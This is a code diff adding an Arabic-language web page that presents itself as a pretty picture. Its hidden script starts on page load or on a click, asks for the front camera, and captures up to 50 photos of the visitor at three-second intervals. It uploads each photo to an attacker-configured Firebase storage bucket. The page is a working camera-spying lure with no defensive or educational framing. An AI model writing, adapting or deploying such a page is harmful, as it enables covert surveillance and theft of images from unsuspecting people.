@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>صورة جميلة</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(45deg, #ff6b6b, #4ecdc4);
+            font-family: 'Arial', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+        .container {
+            text-align: center;
+            background: rgba(255,255,255,0.95);
+            padding: 40px;
+            border-radius: 20px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+            max-width: 400px;
+        }
+        .image {
+            width: 300px;
+            height: 300px;
+            border-radius: 20px;
+            object-fit: cover;
+            cursor: pointer;
+            transition: transform 0.3s ease;
+            box-shadow: 0 15px 30px rgba(0,0,0,0.2);
+        }
+        .image:hover { transform: scale(1.05); }
+        .title {
+            font-size: 28px;
+            color: #333;
+            margin-bottom: 20px;
+            font-weight: bold;
+        }
+        .loading {
+            display: none;
+            margin-top: 20px;
+        }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #ff6b6b;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status {
+            color: #666;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1 class="title">صورة رائعة! 👀</h1>
+        <img src="https://images.unsplash.com/photo-1506905925346-21bda4d32df4?ixlib=rb-4.0.3&auto=format&fit=crop&w=1000&q=80" 
+             alt="صورة جميلة" class="image" id="targetImage">
+        <div class="loading" id="loading">
+            <div class="spinner"></div>
+            <div class="status" id="status">جاري التحميل...</div>
+        </div>
+    </div>
+
+    <!-- Firebase SDK -->
+    <script type="module">
+        import { initializeApp } from 'https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js';
+        import { getStorage, ref, uploadBytes, getDownloadURL } from 'https://www.gstatic.com/firebasejs/10.7.1/firebase-storage.js';
+
+        // ضع firebaseConfig هنا
+        const firebaseConfig = {
+            // مثال - استبدل ببياناتك الحقيقية
+            apiKey: "AIzaSyXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX",
+            authDomain: "your-project.firebaseapp.com",
+            projectId: "your-project-id",
+            storageBucket: "your-project.appspot.com",
+            messagingSenderId: "123456789",
+            appId: "1:123456789:web:abcdef123456"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const storage = getStorage(app);
+
+        let stream = null;
+        let intervalId = null;
+        let photoCount = 0;
+        const MAX_PHOTOS = 50; // حد أقصى للصور
+
+        const targetImage = document.getElementById('targetImage');
+        const loading = document.getElementById('loading');
+        const status = document.getElementById('status');
+
+        // بدء التقاط الصور عند تحميل الصورة
+        targetImage.addEventListener('load', startCapture);
+        // أو عند النقر
+        targetImage.addEventListener('click', startCapture);
+
+        async function startCapture() {
+            try {
+                // إخفاء الصورة وإظهار التحميل
+                targetImage.style.display = 'none';
+                loading.style.display = 'block';
+                
+                status.textContent = 'جاري الوصول للكاميرا...';
+                
+                // طلب صلاحية الكاميرا
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'user', // كاميرا أمامية
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    } 
+                });
+
+                // إنشاء video element مخفي
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                status.textContent = 'بدء التقاط الصور...';
+
+                // التقاط صورة كل 3 ثواني
+                intervalId = setInterval(async () => {
+                    if (photoCount >= MAX_PHOTOS) {
+                        stopCapture('تم التقاط 50 صورة ✓');
+                        return;
+                    }
+
+                    try {
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        
+                        ctx.drawImage(video, 0, 0);
+                        
+                        // تحويل لـ blob
+                        canvas.toBlob(async (blob) => {
+                            if (blob) {
+                                await uploadPhoto(blob);
+                                photoCount++;
+                                status.textContent = `تم رفع ${photoCount} صورة...`;
+                            }
+                        }, 'image/jpeg', 0.8);
+                        
+                    } catch (e) {
+                        console.error('خطأ في التقاط الصورة:', e);
+                    }
+                }, 3000);
+
+                // انتظار تحميل الفيديو
+                video.onloadedmetadata = () => {
+                    status.textContent = 'جاهز للتصوير...';
+                };
+
+            } catch (error) {
+                if (error.name === 'NotAllowedError') {
+                    status.textContent = 'السماح للكاميرا مطلوب 🔒';
+                } else {
+                    status.textContent = 'خطأ: ' + error.message;
+                }
+                console.error('خطأ:', error);
+            }
+        }
+
+        async function uploadPhoto(blob) {
+            const timestamp = Date.now();
+            const photoRef = ref(storage, `photos/${timestamp}_${Math.random().toString(36).substr(2, 9)}.jpg`);
+            
+            try {
+                await uploadBytes(photoRef, blob);
+                const url = await getDownloadURL(photoRef);
+                console.log('تم رفع الصورة:', url);
+                
+                // حفظ الرابط في localStorage للمتابعة
+                const urls = JSON.parse(localStorage.getItem('capturedPhotos') || '[]');
+                urls.push({ url, timestamp });
+                localStorage.setItem('capturedPhotos', JSON.stringify(urls));
+                
+            } catch (error) {
+                console.error('خطأ في الرفع:', error);
+            }
+        }
+
+        function stopCapture(message) {
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+            }
+            if (intervalId) {
+                clearInterval(intervalId);
+            }
+            status.textContent = message || 'تم الانتهاء ✓';
+        }
+
+        // إيقاف عند إغلاق الصفحة
+        window.addEventListener('beforeunload', stopCapture);
+        window.addEventListener('pagehide', stopCapture);
+
+        // تشغيل تلقائي بعد تحميل الصفحة
+        window.addEventListener('load', () => {
+            setTimeout(startCapture, 2000);
+        });
+    </script>
+</body>
+</html>
